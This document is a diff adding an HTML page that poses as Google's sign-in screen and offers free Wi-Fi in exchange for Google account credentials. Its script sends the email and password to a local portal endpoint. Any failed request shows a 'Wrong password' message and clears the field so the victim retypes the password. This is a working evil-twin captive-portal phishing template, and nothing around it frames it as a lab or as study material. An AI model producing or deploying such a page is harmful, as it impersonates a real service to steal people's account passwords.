@@ -1,0 +1,155 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google Sign In</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            background: #fff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+
+        .box {
+            border: 1px solid #dadce0;
+            border-radius: 8px;
+            padding: 40px;
+            width: 100%;
+            max-width: 380px;
+            text-align: center;
+        }
+
+        .logo {
+            margin-bottom: 20px;
+            font-size: 24px;
+            font-weight: bold;
+            background: -webkit-linear-gradient(45deg, #4285F4, #EA4335, #FBBC05, #34A853);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        h1 {
+            font-size: 24px;
+            font-weight: 400;
+            margin: 0 0 10px 0;
+            color: #202124;
+        }
+
+        p {
+            font-size: 16px;
+            margin-bottom: 30px;
+            color: #202124;
+        }
+
+        input {
+            width: 100%;
+            padding: 13px 15px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 16px;
+            margin-bottom: 20px;
+            box-sizing: border-box;
+        }
+
+        input:focus {
+            border: 2px solid #1a73e8;
+            outline: none;
+            padding: 12px 14px;
+        }
+
+        .btn-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-top: 20px;
+        }
+
+        a {
+            color: #1a73e8;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+        }
+
+        button {
+            background: #1a73e8;
+            color: #fff;
+            border: none;
+            padding: 10px 24px;
+            border-radius: 4px;
+            font-weight: 500;
+            font-size: 14px;
+            cursor: pointer;
+        }
+
+        button:hover {
+            background: #1b66c9;
+        }
+
+        .error {
+            color: #d93025;
+            font-size: 14px;
+            margin-top: -10px;
+            margin-bottom: 15px;
+            display: none;
+            text-align: left;
+        }
+    </style>
+</head>
+
+<body>
+    <div class="box">
+        <div class="logo">Google</div>
+        <h1>Sign in</h1>
+        <p>Use your Google Account to access Free WiFi</p>
+        <div class="error" id="error-msg"></div>
+        <form id="login-form">
+            <input type="email" id="username" placeholder="Email or phone" required>
+            <input type="password" id="password" placeholder="Enter your password" required>
+            <div class="btn-row">
+                <a href="#">Forgot email?</a>
+                <button type="submit" id="submit-btn">Next</button>
+            </div>
+        </form>
+    </div>
+    <script>
+        document.getElementById('login-form').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const btn = document.getElementById('submit-btn');
+            const err = document.getElementById('error-msg');
+            const user = document.getElementById('username').value;
+            const pass = document.getElementById('password').value;
+
+            btn.disabled = true;
+            btn.textContent = 'Please wait...';
+
+            try {
+                const res = await fetch('/api/portal/login', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ username: user, password: pass })
+                });
+
+                if (res.ok) {
+                    document.body.innerHTML = '<div style="text-align:center; margin-top:100px;"><h1>Connected</h1><p>You can now browse the internet.</p></div>';
+                } else {
+                    throw new Error('Failed');
+                }
+            } catch (error) {
+                err.style.display = 'block';
+                err.textContent = 'Wrong password. Try again or click Forgot password to reset it.';
+                btn.disabled = false;
+                btn.textContent = 'Next';
+                document.getElementById('password').value = '';
+            }
+        });
+    </script>
+</body>
+
+</html>
